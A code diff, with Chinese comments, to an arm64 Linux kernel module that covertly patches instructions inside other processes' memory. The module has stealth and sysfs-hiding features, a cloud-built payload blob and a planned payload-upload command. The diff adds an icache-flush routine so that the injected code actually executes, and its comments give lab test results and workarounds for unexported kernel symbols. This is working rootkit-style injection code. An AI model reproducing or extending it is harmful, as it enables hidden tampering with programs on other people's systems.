@@ -34,7 +34,9 @@
 #include <linux/ptrace.h>
 #include <asm/ptrace.h>
 #include <linux/kobject.h>
-#include <linux/mm.h>		/* access_process_vm / FOLL_FORCE */
+#include <linux/mm.h>		/* access_process_vm / FOLL_FORCE / get_user_pages_remote */
+#include <asm/cacheflush.h>	/* __flush_icache_range（本机已导出） */
+#include <linux/processor.h>	/* cpu_relax */
 #include <linux/pid.h>		/* find_get_pid / pid_task / put_pid */
 
 /* 云端会在仓库根生成 payload_blob.h（payload.bin 的 C 数组） */
@@ -67,6 +69,7 @@ struct mh_priv {
 /* 前向声明：ioctl 分发在上面，实现放在下面 */
 static int mh_patch_set(unsigned long uptr);
 static int mh_patch_cmd(unsigned int nr, unsigned long arg);
+static int mh_flush_icache(int pid, unsigned long addr, unsigned int len);
 static int mh_arm(int pid);
 static void mh_disarm(void);
 static int mh_report_delivered(void);
@@ -219,6 +222,7 @@ static struct mh_patch mh_patches[mh_MAX_PATCH];
 static int mh_patch_cnt;
 static int mh_patch_tpid;
 static unsigned long mh_patch_hits;
+static unsigned long mh_icache_hits;
 
 /*
  * CFI：内核调 mod->init / fops 回调前走 __cfi_slowpath，再用模块的
@@ -294,7 +298,7 @@ static long mh_ioctl(struct file *file, unsigned int cmd, unsigned long arg)
 	struct mh_priv *priv;
 
 	/* M1 零载体补丁：编号接在 mh_CMD_UNSTEALTH(20) 之后，不进 switch */
-	if (_IOC_NR(cmd) > mh_CMD_UNSTEALTH && _IOC_NR(cmd) <= 23)
+	if (_IOC_NR(cmd) > mh_CMD_UNSTEALTH && _IOC_NR(cmd) <= 24)
 		return mh_patch_cmd(_IOC_NR(cmd), arg);
 
 	priv = file->private_data;
@@ -1145,6 +1149,84 @@ static int mh_sysfs_hide(int on)
 	return ret;
 }
 
+/*
+ * 目标页的 I-cache 一致性（2026-12-12 真机实测：**不怎么刷就不生效**）
+ *
+ * 实测证据（lab/patchtgt，靶标自己打印自己的代码字节）：
+ *   补丁后：目标进程读自己入口 8 字节 = d65f03c052800540  （mov w0,#0x2a; ret）
+ *   补丁后：目标实际返回值 r=7                            （CPU 还在执行旧指令）
+ *   dmesg : PATCH write done=1
+ * ⇒ 字节确实落到目标的映射里，但 **icache 没失效**，CPU 继续取旧指令。
+ *   旧规则里「access_process_vm 写路径已代刷 icache」在本机不成立。
+ *
+ * 解法（依据本机 `__ksymtab_*` 实测）：
+ *   * `__flush_icache_range` **导出**（ksymtab=1）——arm64 的 flush_icache_range 实体；
+ *     它跑 `dc civac`（广播到 PoC） + `ic ivau`（广播到 PoU），所以**只在本 CPU 调一次即可**，
+ *     不需要 on_each_cpu。
+ *   * 但它要的是**内核线性映射 VA**，所以我们得先把用户地址变成 struct page：
+ *     `down_read_trylock`（导出，是真函数） + `get_user_pages_remote`（导出）→ `page_to_phys` + `__va`。
+ *   * `up_read` / `__put_page` / `mmput` / `get_task_mm` 都已导出。
+ *
+ * 不能用 `mmap_read_lock()`：它展开出的 `rwsem_down_read_slowpath` 本机**未导出**，
+ * insmod 会直接 Unknown symbol。所以用 trylock + 有限次自旋（拿不到就报 EAGAIN，不静默略过）。
+ */
+static int mh_flush_icache(int pid, unsigned long addr, unsigned int len)
+{
+	struct pid *p;
+	struct task_struct *t;
+	struct mm_struct *mm;
+	struct page *pg = NULL;
+	unsigned long off, kva;
+	int i, got, ret = -ESRCH;
+	long gup;
+
+	if (!len)
+		return 0;
+	p = find_get_pid(pid);
+	if (!p)
+		return -ESRCH;
+	t = pid_task(p, PIDTYPE_PID);
+	if (!t) {
+		put_pid(p);
+		return -ESRCH;
+	}
+	mm = get_task_mm(t);
+	if (!mm) {
+		put_pid(p);
+		return -EINVAL;
+	}
+
+	for (i = 0; i < 200; i++) {
+		if (down_read_trylock(&mm->mmap_sem))
+			break;
+		cpu_relax();
+	}
+	if (i == 200) {
+		pr_warn("%s: icache flush: mmap_sem busy, skip %lx\n", TAG, addr);
+		ret = -EAGAIN;
+		goto out;
+	}
+
+	gup = get_user_pages_remote(mm, addr & PAGE_MASK, 1, 0, &pg, NULL, NULL);
+	up_read(&mm->mmap_sem);
+	if (gup != 1) {
+		pr_warn("%s: icache flush: gup %lx -> %ld\n", TAG, addr, gup);
+		ret = -EFAULT;
+		goto out;
+	}
+
+	off = addr & ~PAGE_MASK;
+	kva = (unsigned long)__va(page_to_phys(pg)) + off;
+	__flush_icache_range(kva, kva + len);
+	__put_page(pg);
+	mh_icache_hits++;
+	ret = 0;
+out:
+	mmput(mm);
+	put_pid(p);
+	return ret;
+}
+
 /* 跨 mm 读写：任意上下文都能用（不要求跑在目标进程里）。
  *
  * 符号实测（2026-12-12，`__ksymtab_*` 计数）：access_process_vm 已导出。
@@ -1156,8 +1238,8 @@ static int mh_sysfs_hide(int on)
  *   —— 收的是 `struct task_struct *`，不是 mm_struct；它内部自己 get_task_mm/mmput。
  *   （`__access_remote_vm` 才收 mm_struct，但本机未导出。）
  *
- * write 带 FOLL_FORCE|FOLL_WRITE：只读私有映射（r-x 代码页、rodata）会 COW 成
- * 可写脏页；内核在 copy_to_user_page 里已经做了 flush_dcache/flush_icache。
+ * 写只读私有映射（r-x 代码页、rodata）必须带 FOLL_FORCE|FOLL_WRITE：会 COW 成
+ * 可写脏页。但**它不会帮你刷 icache**——改代码后必须另外调 mh_flush_icache()。
  */
 static int mh_xmm(int pid, unsigned long addr, void *buf, int len, int write)
 {
@@ -1196,6 +1278,7 @@ static int mh_patch_apply(int restore)
 				continue;
 			n = mh_xmm(mh_patch_tpid, p->addr, p->orig, p->len, 1);
 			if (n == p->len) {
+				mh_flush_icache(mh_patch_tpid, p->addr, p->len);
 				p->applied = 0;
 				done++;
 			} else {
@@ -1220,6 +1303,8 @@ static int mh_patch_apply(int restore)
 			memset(p->orig, 0, sizeof(p->orig));
 			continue;
 		}
+		/* 不刷 icache 就写不生效：目标自己读得到新字节，但 CPU 还执行旧指令 */
+		mh_flush_icache(mh_patch_tpid, p->addr, p->len);
 		p->applied = 1;
 		mh_patch_hits++;
 		done++;
@@ -1273,7 +1358,9 @@ static int mh_patch_cmd(unsigned int nr, unsigned long arg)
 		return (int)(((mh_patch_cnt & 0xff) << 24) |
 			     ((applied & 0xff) << 16) |
 			     ((int)(mh_patch_hits & 0xffff)));
-	default:		/* 24 留给 M3 的载荷上传 */
+	case 24:	/* ICACHEHITS：icache 刷成功次数 */
+		return (int)(mh_icache_hits & 0x7fffffff);
+	default:		/* 25 留给 M3 的载荷上传 */
 		return -ENOTTY;
 	}
 }
